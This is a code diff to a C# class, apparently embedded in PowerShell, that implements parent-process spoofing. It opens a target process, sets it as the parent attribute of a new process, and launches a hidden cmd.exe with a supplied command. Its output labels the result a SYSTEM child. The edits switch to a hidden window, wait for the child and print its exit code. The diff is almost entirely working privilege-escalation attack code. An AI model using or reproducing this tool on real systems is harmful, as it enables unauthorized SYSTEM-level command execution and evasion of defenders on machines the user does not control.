@@ -22,7 +22,9 @@ public class PS {
   [DllImport("kernel32.dll")] static extern bool CloseHandle(IntPtr h);
   [DllImport("kernel32.dll",SetLastError=true)] static extern bool InitializeProcThreadAttributeList(IntPtr l,int c,int f,ref IntPtr s);
   [DllImport("kernel32.dll",SetLastError=true)] static extern bool UpdateProcThreadAttribute(IntPtr l,uint f,IntPtr a,IntPtr v,IntPtr s,IntPtr p,IntPtr r);
-  [DllImport("kernel32.dll",SetLastError=true)] static extern bool CreateProcess(string ap,string cl,IntPtr pa,IntPtr ta,bool ih,uint fl,IntPtr env,string dir,ref SIEX si,out PI pi);
+  [DllImport("kernel32.dll",SetLastError=true,CharSet=CharSet.Unicode)] static extern bool CreateProcess(string ap,System.Text.StringBuilder cl,IntPtr pa,IntPtr ta,bool ih,uint fl,IntPtr env,string dir,ref SIEX si,out PI pi);
+  [DllImport("kernel32.dll")] static extern uint WaitForSingleObject(IntPtr h,uint ms);
+  [DllImport("kernel32.dll")] static extern bool GetExitCodeProcess(IntPtr h,out uint c);
   public static int Run(int trayPid,int svcPid,string cmd){
     IntPtr hTray=OpenProcess(0x40,false,trayPid);
     if(hTray==IntPtr.Zero){Console.WriteLine("[-] open tray fail "+Marshal.GetLastWin32Error());return 0;}
@@ -44,9 +46,14 @@ public class PS {
     InitializeProcThreadAttributeList(si.lst,1,0,ref lp);
     IntPtr pmem=Marshal.AllocHGlobal(IntPtr.Size); Marshal.WriteIntPtr(pmem,parent);
     UpdateProcThreadAttribute(si.lst,0,(IntPtr)0x00020000,pmem,(IntPtr)IntPtr.Size,IntPtr.Zero,IntPtr.Zero);
-    PI pi; bool ok=CreateProcess(null,cmd,IntPtr.Zero,IntPtr.Zero,false,0x00080000,IntPtr.Zero,null,ref si,out pi);
-    Console.WriteLine(ok?("[+] spawned pid "+pi.pid+" as SYSTEM child"):("[-] CreateProcess fail "+Marshal.GetLastWin32Error()));
-    return ok?pi.pid:0;
+    PI pi; System.Text.StringBuilder sb=new System.Text.StringBuilder(cmd);
+    bool ok=CreateProcess(@"C:\Windows\System32\cmd.exe",sb,IntPtr.Zero,IntPtr.Zero,false,0x08080000,IntPtr.Zero,null,ref si,out pi);
+    if(!ok){Console.WriteLine("[-] CreateProcess fail err="+Marshal.GetLastWin32Error());return 0;}
+    Console.WriteLine("[+] spawned pid "+pi.pid+", waiting for it to finish...");
+    WaitForSingleObject(pi.hp,8000);
+    uint ec=999; GetExitCodeProcess(pi.hp,out ec);
+    Console.WriteLine("[*] child exit code = "+ec);
+    return (int)pi.pid;
   }
 }
 "@
